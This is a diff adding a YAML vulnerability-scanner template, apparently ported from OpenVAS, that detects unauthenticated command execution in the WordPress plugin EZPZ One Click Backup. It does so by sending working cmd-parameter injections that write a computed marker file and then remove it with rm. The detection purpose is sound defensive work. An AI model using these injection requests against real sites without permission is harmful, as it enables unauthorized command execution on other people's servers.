@@ -1,0 +1,91 @@
+# WordPress plugin EZPZ One Click Backup <= 12.03.10 — OS command execution through ezpz-archive-cmd.php (cmd)
+#
+# functions/ezpz-archive-cmd.php of the plugin runs the cmd parameter as a shell command, unauthenticated, with the
+# functions folder as working directory. The command output can be written into the plugin's backups folder, which
+# the web server serves.
+#
+# Detection (benign, self-cleaning): in each of the usual WordPress folders, request
+# ezpz-archive-cmd.php?cmd=echo NOCTIS$((A*B))>../backups/<random>.txt with A and B random. The file is read back
+# over HTTP and must hold NOCTIS<A*B>, a value that never appears in a request, then removed with cmd=rm. QoD 97.
+#
+# Source: OpenVAS/Greenbone NVT 2014/gb_wordpress_ezpz_one_click_backup_cmd_exec.nasl (GPL-2.0-only).
+# Improvement: computed marker instead of the id output, so a server that reflects requests or serves any file is
+# not reported.
+uid: cccade40-0613-40aa-a2ca-3485720cb37d
+name: "WordPress EZPZ One Click Backup plugin cmd parameter command execution"
+description: |
+  The functions/ezpz-archive-cmd.php script of the WordPress plugin EZPZ One Click Backup (12.03.10 and earlier)
+  passes its cmd parameter to a shell, so any client can run commands as the web server user without logging in.
+
+  In each of the usual WordPress folders the test asks the script to run an echo of "NOCTIS" and the product of
+  two random numbers into a random text file in the plugin's backups folder, reads that file back over HTTP and
+  reports the finding when the product is in it. The file is removed afterwards. The product never appears in a
+  request, so a server that reflects requests is not reported.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, ezpz-one-click-backup, command-injection, rce, unauthenticated, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-out
+    action: set_var
+    var_name: out_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: expr
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let f = "noctis" + substr(oob_token, 0, 7) + ".txt";
+      let base = "/wp-content/plugins/ezpz-one-click-backup/";
+      #{ file: f, backups: base + "backups/" + f, product: "NOCTIS" + (a * b), run: base + "functions/ezpz-archive-cmd.php?cmd=echo%20NOCTIS$((" + a + "*" + b + "))%3e../backups/" + f, rm: base + "functions/ezpz-archive-cmd.php?cmd=rm%20../backups/" + f }
+    store_as: ex
+
+  - id: run
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}{{ex.run}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: run_r
+
+  - id: read
+    action: http_request
+    method: GET
+    path: "{{dir}}{{ex.backups}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "run_r.connected"
+    store_as: out_r
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}{{ex.rm}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "run_r.connected && out_r.status == 200"
+    store_as: rm_r
+
+  - id: report
+    action: match
+    source: out_r.body
+    pattern: "NOCTIS[0-9]+"
+    condition: "out_r.status == 200 && stridx(out_r.body, ex.product) >= 0"
+    on_match:
+      finding:
+        title: "WordPress EZPZ One Click Backup plugin cmd parameter command execution"
+        description: "ezpz-archive-cmd.php ran an echo command passed in the cmd parameter: the file it wrote in the backups folder held a product of two random numbers that never appeared in a request, so any client can run commands as the web server user. The file was removed afterwards."
+        remediation: "Remove the EZPZ One Click Backup plugin or block access to its functions folder; no fixed release exists."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "ezpz-archive-cmd.php cmd injection wrote {{ex.product}} to {{ex.file}}, read back over HTTP in {{dir}}/wp-content/plugins/ezpz-one-click-backup/backups/"
+      stop: true
